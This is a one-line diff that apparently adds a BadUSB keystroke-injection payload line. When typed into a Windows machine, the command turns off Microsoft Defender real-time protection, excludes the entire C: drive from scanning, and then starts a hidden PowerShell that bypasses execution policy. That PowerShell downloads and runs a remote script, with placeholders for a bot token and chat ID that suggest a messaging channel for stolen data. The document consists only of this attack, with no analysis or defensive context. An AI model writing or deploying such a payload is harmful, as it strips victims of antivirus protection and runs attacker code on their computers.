@@ -1,0 +1,1 @@
+STRING powershell.exe -Command "Set-MpPreference -DisableRealtimeMonitoring $true; Add-MpPreference -ExclusionPath 'C:\'; Start-Sleep -Seconds 5; powershell -w h -NoP -Ep Bypass -Command '$bt='#BOT_TOKEN'; $ci='#CHAT_ID'; irm #SCRIPT_URL | iex'"
